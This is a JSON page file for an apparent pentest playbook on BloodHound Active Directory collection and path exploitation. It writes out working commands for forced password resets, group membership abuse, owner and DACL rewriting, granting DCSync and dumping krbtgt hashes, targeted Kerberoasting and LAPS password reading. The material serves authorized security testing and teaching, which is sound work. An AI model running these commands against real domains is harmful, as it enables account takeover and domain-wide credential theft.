@@ -1,0 +1,731 @@
+{
+ "id": "4011e51238b58166a55fdc874266ec93",
+ "slug": "bloodhound",
+ "title": "BloodHound — Collection and Path Analysis",
+ "navTitle": "",
+ "icon": "🐕",
+ "sector": "ad",
+ "group": "ad",
+ "groupLabel": "Active Directory",
+ "kind": "ad",
+ "order": 20,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "bloodhound",
+  "ad"
+ ],
+ "description": "collect AD relationship data once, then use it to answer a single question — what is the shortest path from a principal I control to Domain Admin? — and exploit the first edge on that path.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "bloodhound-collection-options",
+   "title": "Collection options",
+   "rawTitle": "Collection options",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Collector",
+      "Run from",
+      "Best when",
+      "Output"
+     ],
+     "rows": [
+      [
+       "`bloodhound-python`",
+       "Kali",
+       "you have domain credentials and can reach the DC",
+       "JSON files"
+      ],
+      [
+       "`nxc ldap --bloodhound`",
+       "Kali",
+       "one command, no Python dependency",
+       "JSON files"
+      ],
+      [
+       "`SharpHound.exe`",
+       "Windows host",
+       "you are already on a domain-joined box; richest session data",
+       "ZIP"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "All three produce the same graph. Collect **once per engagement**; re-collecting after every change wastes time."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-collection",
+   "title": "Collection",
+   "rawTitle": "A. Collection",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "bloodhound-01",
+     "n": "01",
+     "title": "Collect with bloodhound-python",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "bloodhound-python -u <USERNAME> -p <PASSWORD> -d <DOMAIN> -ns <DOMAIN_CONTROLLER_IP> -c All"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`INFO: Found AD domain`, `INFO: Done in 00M 42S`, and a set of <code>.json files in the current directory.",
+      "decision": "collection completes → Step 04. DNS errors → add `-dc <DOMAIN_CONTROLLER_IP>` or point `-ns` at the DC. Access denied on sessions → Step 02 or `-c DCOnly`.",
+      "next": "Step 04.",
+      "mistake": "running with `-c All` from a host that cannot reach every member server — session collection fails and you waste minutes. Use `-c DCOnly` for a fast, reliable baseline, then add `Session` later.",
+      "evidence": "the JSON file list and the collector's log."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-02",
+     "n": "02",
+     "title": "Collect with NetExec",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p <PASSWORD> --bloodhound -c All"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`BloodHound` in the nxc output and JSON files written to the working directory.",
+      "decision": "works → Step 04. `LDAP signing` or `channel binding` errors → use LDAPS or fall back to Step 01.",
+      "next": "Step 04.",
+      "mistake": "forgetting `-c All` — without it you may get only a partial collection.",
+      "evidence": "the nxc output and the resulting files."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-03",
+     "n": "03",
+     "title": "Collect with SharpHound (Windows)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "cmd",
+       "code": "SharpHound.exe -c All --zipfilename loot.zip\nSharpHound.exe -c DCOnly --zipfilename dc.zip"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`loot.zip` in the current directory.",
+      "decision": "AV removes SharpHound → use `bloodhound-python` from Kali instead of fighting the AV.",
+      "next": "transfer the ZIP to Kali and Step 04.",
+      "mistake": "running `-c All` from a workstation with no privileges — session collection is noisy and may be blocked by the domain. `DCOnly` is safer for a first pass.",
+      "evidence": "the ZIP filename and collection log."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-04",
+     "n": "04",
+     "title": "Verify and import",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls -la *.json *.zip 2>/dev/null\npython3 -c \"import json,glob; [print(f, len(json.load(open(f))['data'])) for f in glob.glob('*_users.json')]\"\nsudo neo4j start\nbloodhound --no-sandbox"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a non-trivial user/computer count, then a successful import in the BloodHound GUI (Database Info shows the domain).",
+      "decision": "counts look sane → Step 05. Empty or tiny counts → re-collect (Step 01) with the DC as `-dc`.",
+      "next": "Step 05.",
+      "mistake": "importing a ZIP that contains only `computers.json`. Check that users, groups and `gpos` are present before trusting the graph.",
+      "evidence": "the file list and the database info panel."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-querying",
+   "title": "Querying",
+   "rawTitle": "B. Querying",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "bloodhound-05",
+     "n": "05",
+     "title": "Shortest path to Domain Admin",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "javascript",
+       "code": "MATCH p=shortestPath((u:User {name:\"<USERNAME>@<DOMAIN>\"})-[*1..]->(g:Group {name:\"DOMAIN ADMINS@<DOMAIN>\"}))\nRETURN p"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a path of 2-6 hops; the edges are the exploitation steps.",
+      "decision": "a path exists → read the **first** edge from your user and go to Section C. No path → check `Domain Users` → `Domain Admins` via nested groups, and re-collect.",
+      "next": "Section C.",
+      "mistake": "reading the whole path and trying to exploit the last hop. You must walk it in order, starting from the only principal you control.",
+      "evidence": "a screenshot of the path with the edge labels."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-06",
+     "n": "06",
+     "title": "Mark what you own",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "javascript",
+       "code": "MATCH p=shortestPath((o {owned:true})-[*1..]->(g:Group {name:\"DOMAIN ADMINS@<DOMAIN>\"}))\nRETURN p"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "every credential you have collected marked owned — users, computers, and groups.",
+      "decision": "multiple owned principals → query the shortest path from **any** owned node:",
+      "next": "Section C.",
+      "mistake": "marking only the first user. The account you got from a share may be the better starting point.",
+      "evidence": "the owned-node list."
+     },
+     "nextStep": "",
+     "notes": "Right-click the principal you control → **Mark as Owned**. Then re-run Step 05; owned nodes get a skull and shortcut the analysis.",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-07",
+     "n": "07",
+     "title": "High-value queries",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "javascript",
+       "code": "MATCH (u:User {hasspn:true}) RETURN u.name\nMATCH (u:User {dontreqpreauth:true}) RETURN u.name\nMATCH (c {unconstraineddelegation:true}) RETURN c.name\nMATCH (u:User)-[:HasSession]->(c:Computer) WHERE u.admincount=true RETURN u.name, c.name\nMATCH p=(a)-[:GenericAll|GenericWrite|WriteOwner|WriteDacl|ForceChangePassword]->(b) RETURN p"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "Kerberoastable service accounts, AS-REP roastable users, unconstrained delegation hosts, and DA sessions on member servers.",
+      "decision": "an ACL edge from an owned principal → Section C. A DA session → target that computer with the credential you hold.",
+      "next": "Section C or lateral movement.",
+      "mistake": "chasing a Kerberoastable account with no path to DA. Check the path first, then crack.",
+      "evidence": "the query results."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-exploiting-the-edges",
+   "title": "Exploiting the edges",
+   "rawTitle": "C. Exploiting the edges",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "bloodhound-08",
+     "n": "08",
+     "title": "ForceChangePassword",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "net rpc password \"<TARGET_USER>\" -U \"<DOMAIN>/<USERNAME>%<PASSWORD>\" -S <DOMAIN_CONTROLLER_IP>\n# alternative, if net rpc is unavailable\nimpacket-changepasswd -altuser '<DOMAIN>/<USERNAME>' -altpass '<PASSWORD>' -reset -newpass '<NEW_PASSWORD>' '<DOMAIN>/<TARGET_USER>'@<DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Password changed` or a successful bind.",
+      "decision": "success → authenticate as `<TARGET_USER>` and re-run Step 05 with the new owned node.",
+      "next": "Step 06.",
+      "mistake": "changing a password that is in use by a service or a live session, breaking the box. Prefer accounts the path needs, not critical service accounts.",
+      "evidence": "the command and the successful authentication as the target."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-09",
+     "n": "09",
+     "title": "GenericAll on a user",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# GenericAll includes ResetPassword: this is the Step 08 command, reused\nnet rpc password \"<TARGET_USER>\" -U \"<DOMAIN>/<USERNAME>%<PASSWORD>\" -S <DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Password changed`, then a fresh login as `<TARGET_USER>`.",
+      "decision": "reset succeeds → you own the target; re-run Step 05 and mark the new account owned. If the target is a DA, stop and collect proof.",
+      "next": "Step 06 (re-mark owned and re-collect) or Step 08 if the reset is refused.",
+      "mistake": "assuming GenericAll always means \"take over the account immediately\". Check whether the account is `Account is sensitive and cannot be delegated` or protected by `AdminSDHolder`.",
+      "evidence": "the ACL edge, the reset, and the login."
+     },
+     "nextStep": "",
+     "notes": "GenericAll on a user includes the right to reset their password — same action as **Step 08**, with no extra tooling. Use the command below; it is the Step 08 reset.",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-10",
+     "n": "10",
+     "title": "AddMember / GenericAll on a group",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "net rpc group addmem \"<GROUP>\" \"<TARGET_USER>\" -U \"<DOMAIN>/<USERNAME>%<PASSWORD>\" -S <DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "no error, then group membership confirmed with `net rpc group members`.",
+      "decision": "works → re-collect or refresh BloodHound; your new group may open a path.",
+      "next": "Step 05 again.",
+      "mistake": "adding yourself to `Domain Admins` when the edge is on a lesser group — read the edge target. Adding to a privileged group is loud; do it only when it is the path.",
+      "evidence": "the membership before and after."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-11",
+     "n": "11",
+     "title": "WriteOwner",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-owneredit -action write -new-owner '<USERNAME>' -target '<TARGET>' -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'\nimpacket-dacledit -action write -rights FullControl -principal '<USERNAME>' -target '<TARGET>' -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Owner changed` then `DACL modified` — you are now owner **and** have FullControl, which turns WriteOwner into GenericAll.",
+      "decision": "owneredit succeeds but dacledit fails → grant yourself only the specific right you need (e.g. `ResetPassword`).",
+      "next": "Step 08 or Step 10 depending on the target type.",
+      "mistake": "stopping after taking ownership. Ownership alone gives you the **ability** to change the DACL — you still have to do it.",
+      "evidence": "the ACL before/after and the action that followed."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-12",
+     "n": "12",
+     "title": "WriteDACL to DCSync",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-dacledit -action write -rights DCSync -principal '<USERNAME>' -target-dn 'DC=<DOMAIN>,DC=<TLD>' -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'\nimpacket-secretsdump -just-dc-ntlm <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`DACL modified` then the `krbtgt` hash from secretsdump.",
+      "decision": "DCSync rights granted → you have domain-wide credential access. This is the end of the chain.",
+      "next": "pass-the-hash or golden ticket (advanced).",
+      "mistake": "writing DCSync on the wrong object. The target must be the **domain root** (`DC=…`), not a user.",
+      "evidence": "the DACL change and the dump."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-13",
+     "n": "13",
+     "title": "GenericWrite (targeted Kerberoast or logon script)",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Environment Dependent",
+     "statusRaw": "Environment Dependent",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# set an SPN, then roast (bloodyAD or PowerView on Windows)\n# bloodyAD is not installed on this host: use PowerView from a Windows session\nimpacket-GetUserSPNs <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -request -outputfile kerb.txt"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "writing the `servicePrincipalName` needs `bloodyAD` (`pipx install bloodyAD`) or PowerView from a Windows session — `bloodyAD` is **not** installed on the build host used for this audit, which is why this step is **Environment Dependent**. The roast itself uses `impacket-GetUserSPNs`, which is present on Kali.",
+      "lookFor": "a `$krb5tgs$` hash for the target account.",
+      "decision": "crack succeeds → you own the target without changing its password (quieter).",
+      "next": "authenticate as the target.",
+      "mistake": "setting an SPN that collides with an existing one — the write fails or breaks a service.",
+      "evidence": "the modified attribute and the roasted ticket."
+     },
+     "nextStep": "",
+     "notes": "GenericWrite lets you set a `servicePrincipalName` on the target user, making it Kerberoastable, then crack the ticket offline. It can also point `scriptPath` at a file you control.",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "bloodhound-14",
+     "n": "14",
+     "title": "ReadLAPSPassword and gMSA",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p <PASSWORD> -d <DOMAIN> --laps"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a plaintext local administrator password per computer.",
+      "decision": "password returned → use it locally (`--local-auth`) on that host.",
+      "next": "local admin → Post-Exploitation page.",
+      "mistake": "assuming LAPS is deployed everywhere. The edge must exist in BloodHound first.",
+      "evidence": "the retrieved password (redacted) and the host it belongs to."
+     },
+     "nextStep": "",
+     "notes": "If BloodHound shows `ReadLAPSPassword` on a computer, the local admin password is stored in `ms-Mcs-AdmPwd` and readable with that right.",
+     "tables": [],
+     "service": "bloodhound",
+     "tags": [
+      "bloodhound",
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "D. Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "What BloodHound shows",
+      "Do this",
+      "Do **not**"
+     ],
+     "rows": [
+      [
+       "Shortest path from owned to DA",
+       "Exploit the **first** edge (Section C)",
+       "Jump to the last hop"
+      ],
+      [
+       "ForceChangePassword / GenericAll on user",
+       "Reset password (Step 08/09)",
+       "Crack anything"
+      ],
+      [
+       "AddMember on a group",
+       "Add your user (Step 10)",
+       "Add to Domain Admins unless it is the path"
+      ],
+      [
+       "WriteOwner",
+       "owneredit → dacledit (Step 11)",
+       "Stop after taking ownership"
+      ],
+      [
+       "WriteDacl on the domain",
+       "Grant DCSync (Step 12)",
+       "Grant FullControl to everything"
+      ],
+      [
+       "GenericWrite on a user",
+       "Targeted Kerberoast (Step 13)",
+       "Change the password loudly"
+      ],
+      [
+       "ReadLAPSPassword",
+       "Read LAPS (Step 14)",
+       "Assume local admin everywhere"
+      ],
+      [
+       "DA session on a member server",
+       "Target that host",
+       "Attack the DC first"
+      ],
+      [
+       "No path at all",
+       "Re-collect with `-c All`; check nested groups",
+       "Conclude \"AD is hardened\" from one collection"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "E. Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`Could not resolve`",
+       "DNS pointed at Kali",
+       "`-ns <DOMAIN_CONTROLLER_IP>` or `-dc`"
+      ],
+      [
+       "Collection hangs on sessions",
+       "Member servers unreachable",
+       "`-c DCOnly`"
+      ],
+      [
+       "`LDAP signing required`",
+       "DC policy",
+       "Use LDAPS or SharpHound from Windows"
+      ],
+      [
+       "BloodHound shows no data",
+       "Import failed / wrong ZIP",
+       "Check the JSON counts before import"
+      ],
+      [
+       "Neo4j will not start",
+       "Java or stale lock",
+       "`sudo neo4j start`; check `neo4j status`"
+      ],
+      [
+       "No shortest path",
+       "Data stale or path needs a credential you do not have",
+       "Re-collect; check owned nodes"
+      ],
+      [
+       "owneredit `insufficient access`",
+       "You do not actually have WriteOwner",
+       "Verify the edge and the object"
+      ],
+      [
+       "dacledit `could not modify`",
+       "Inheritance/protected object",
+       "Try the specific right, or AdminSDHolder path"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Pivoting variant.** Through a pivot, BloodHound collection needs DNS **and** LDAP to the DC:"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "code": "proxychains4 bloodhound-python -u <USERNAME> -p <PASSWORD> -d <DOMAIN> -ns <DOMAIN_CONTROLLER_IP> --dns-tcp -c DCOnly\nproxychains4 nxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p <PASSWORD> --bloodhound -c All"
+    },
+    {
+     "type": "p",
+     "text": "Proxychains carries TCP only, so UDP DNS fails — add `--dns-tcp` or use IPs. If session collection must reach many hosts, run SharpHound from a compromised Windows host inside the network instead."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-evidence-to-preserve",
+   "title": "Evidence to preserve",
+   "rawTitle": "F. Evidence to preserve",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The shortest-path screenshot with edge labels.",
+      "The ACL edge that justified the action, and the command output that changed it.",
+      "`whoami /groups` or `net group` showing the new membership.",
+      "The final proof: DA shell, DCSync krbtgt line (redacted), or domain admin proof file."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-references",
+   "title": "References",
+   "rawTitle": "H. References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "BloodHound docs: [https://bloodhound.readthedocs.io/](https://bloodhound.readthedocs.io/)",
+      "bloodhound-python: [https://github.com/dirkjanm/BloodHound.py](https://github.com/dirkjanm/BloodHound.py)",
+      "SharpHound: [https://github.com/SpecterOps/SharpHound](https://github.com/SpecterOps/SharpHound)",
+      "BloodHound Cypher cheat sheet: [https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html](https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html)"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "bloodhound-verification-note",
+   "title": "Verification note",
+   "rawTitle": "I. Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "`bloodhound-python`, `nxc` (with `--bloodhound`), `impacket-owneredit`, `impacket-dacledit`, `impacket-changepasswd`, `impacket-secretsdump`, `net` and `rpcclient` are installed here and their help output was checked, so those commands are **Syntax Checked**. `SharpHound.exe`, `bloodyAD` and PowerView are not installed, and no live domain was queried for this page, so those steps are **Documented**; no step is **Lab Tested**."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 14,
+ "commandCount": 14
+}
